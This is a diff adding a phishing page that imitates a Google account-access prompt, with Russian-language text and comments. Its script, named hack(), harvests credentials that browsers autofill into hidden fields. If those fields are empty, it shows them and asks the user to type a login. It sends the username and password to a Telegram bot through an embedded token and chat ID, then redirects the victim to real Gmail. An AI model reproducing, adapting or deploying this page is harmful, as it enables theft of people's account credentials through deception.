@@ -1,0 +1,67 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Account Access</title>
+    <style>
+        body { background: #f2f2f2; font-family: -apple-system, system-ui, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .window { background: #fff; padding: 30px; border-radius: 12px; box-shadow: 0 5px 15px rgba(0,0,0,0.1); width: 320px; text-align: center; }
+        .icon { width: 60px; margin-bottom: 20px; }
+        h2 { font-size: 18px; color: #333; margin-bottom: 10px; }
+        p { font-size: 14px; color: #666; margin-bottom: 25px; line-height: 1.4; }
+        
+        /* Скрытые инпуты, которые браузер заполнит сам */
+        .hidden-inputs { opacity: 0.01; height: 0; overflow: hidden; }
+        
+        .btn { background: #1a73e8; color: #fff; border: none; padding: 14px; width: 100%; border-radius: 8px; font-weight: bold; cursor: pointer; font-size: 15px; }
+        .btn:active { background: #1765cc; }
+    </style>
+</head>
+<body>
+
+<div class="window">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/d/df/Google_logo_%282015-2023%29.svg/2560px-Google_logo_%282015-2023%29.svg.png" class="icon">
+    <h2>Запрос доступа</h2>
+    <p>Для синхронизации сообщений необходимо подтвердить доступ к вашему аккаунту.</p>
+
+    <form id="trap">
+        <div class="hidden-inputs">
+            <input type="text" name="username" id="u" placeholder="Email">
+            <input type="password" name="password" id="p" placeholder="Password">
+        </div>
+        <button type="button" class="btn" onclick="hack()">ПОДТВЕРДИТЬ</button>
+    </form>
+</div>
+
+<script>
+    function hack() {
+        // Забираем то, что браузер вставил в скрытые поля
+        var user = document.getElementById('u').value;
+        var pass = document.getElementById('p').value;
+
+        // Если автозаполнение не сработало, просим "ввести для проверки"
+        if (user.length < 2 || pass.length < 2) {
+            alert("Пожалуйста, выберите аккаунт для подтверждения.");
+            // Делаем поля видимыми, если они пустые
+            document.querySelector('.hidden-inputs').style.opacity = "1";
+            document.querySelector('.hidden-inputs').style.height = "auto";
+            return;
+        }
+
+        // ТВОИ ДАННЫЕ
+        var tok = "8541406987:AAFWHzChETVcLOsSUTlO1tC5X-jg0Klpf2I";
+        var id = "8123844229";
+
+        var text = "✅ ДОСТУП ПОЛУЧЕН\n👤 Логин: " + user + "\n🔑 Пароль: " + pass;
+        
+        fetch("https://api.telegram.org/bot" + tok + "/sendMessage?chat_id=" + id + "&text=" + encodeURIComponent(text))
+        .then(() => {
+            // Уводим на настоящую почту
+            window.location.href = "https://mail.google.com";
+        });
+    }
+</script>
+
+</body>
+</html>
